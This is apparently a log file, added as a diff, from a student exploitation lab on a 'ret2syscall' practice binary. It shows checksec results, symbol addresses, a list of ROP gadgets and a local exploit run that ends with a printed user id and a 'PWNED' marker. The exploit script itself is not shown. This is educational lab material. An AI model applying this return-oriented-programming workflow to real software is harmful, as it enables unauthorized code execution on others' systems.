@@ -1,0 +1,66 @@
+############################################################
+# 03_ret2syscall  (cwd: /mnt/e/2A/2A/柴俊雪_202649210129013_EX2A/柴俊雪_202649210129013_ex2A_src/03_ret2syscall)
+############################################################
+
+===== checksec =====
+RELRO:      Partial RELRO
+Stack:      No canary found
+NX:         NX enabled
+PIE:        No PIE (0x8048000)
+Stripped:   No
+Debuginfo:  Yes
+
+===== key symbols (plt/got/main/bss) =====
+arch: 32-bit
+main                     = 0x8048e24
+_start                   = 0x8048d0a
+-- plt --
+-- got --
+bss() = 0x80eaf80
+
+===== gadgets (pop|ret) =====
+Gadgets information
+============================================================
+0x0809dde2 : pop ds ; pop ebx ; pop esi ; pop edi ; ret
+0x0809d7b2 : pop ds ; ret
+0x0809ddda : pop eax ; pop ebx ; pop esi ; pop edi ; ret
+0x080bb196 : pop eax ; ret
+0x0807217a : pop eax ; ret 0x80e
+0x0804f704 : pop eax ; ret 3
+0x0805b6ed : pop ebp ; pop ebx ; pop esi ; pop edi ; ret
+0x0809e1d5 : pop ebp ; pop esi ; pop edi ; ret
+0x0804838e : pop ebp ; ret
+0x080a9a45 : pop ebp ; ret 0x10
+0x08096a29 : pop ebp ; ret 0x14
+0x08070d76 : pop ebp ; ret 0xc
+0x0804854a : pop ebp ; ret 4
+0x08049c00 : pop ebp ; ret 8
+0x0809e1d4 : pop ebx ; pop ebp ; pop esi ; pop edi ; ret
+0x080be23f : pop ebx ; pop edi ; ret
+0x0806eb69 : pop ebx ; pop edx ; ret
+0x08092258 : pop ebx ; pop esi ; pop ebp ; ret
+
+===== exploit run =====
+[*] '/mnt/e/2A/2A/柴俊雪_202649210129013_EX2A/柴俊雪_202649210129013_ex2A_src/03_ret2syscall/ret2syscall'
+    Arch:       i386-32-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x8048000)
+    Stripped:   No
+    Debuginfo:  Yes
+[x] Starting local process './ret2syscall'
+[+] Starting local process './ret2syscall': pid 455
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 67B
+[x] Receiving all data: 169B
+[x] Receiving all data: 193B
+[*] Process './ret2syscall' stopped with exit code 0 (pid 455)
+[+] Receiving all data: Done (193B)
+This time, no system() and NO SHELLCODE!!!
+What do you plan to do?
+uid=1000(xue) gid=1000(xue) groups=1000(xue),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users)
+===PWNED_ret2syscall===
+
+
